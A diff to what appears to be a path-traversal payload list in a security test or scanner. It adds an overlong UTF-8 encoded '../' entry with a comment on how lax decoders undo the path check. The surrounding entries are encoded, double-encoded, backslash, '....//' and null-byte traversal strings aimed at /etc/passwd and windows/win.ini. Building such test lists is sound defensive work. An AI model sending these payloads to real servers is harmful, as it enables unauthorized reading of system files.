@@ -59,6 +59,9 @@ PAYLOADS = [
     ("backslash ..\\ windows/win.ini", "..\\" * 8 + "windows\\win.ini"),
     ("encoded %2e%2e%2f /etc/passwd", "%2e%2e%2f" * 8 + "etc%2fpasswd"),
     ("double-encoded %252e /etc/passwd", "%252e%252e%252f" * 8 + "etc%252fpasswd"),
+    # Overlong UTF-8: %c0%ae = '.', %c0%af = '/'. A decoder that accepts non-shortest forms
+    # turns these back into ../ after the path check passed (Tokumaru 6; IIS MS00-057, Nimda).
+    ("overlong UTF-8 ../ /etc/passwd", "%c0%ae%c0%ae%c0%af" * 8 + "etc%c0%afpasswd"),
     ("....// bypass /etc/passwd", "....//" * 8 + "etc/passwd"),
     ("absolute /etc/passwd", "/etc/passwd"),
     ("null byte /etc/passwd%00.png", _UP + "etc/passwd%00.png"),
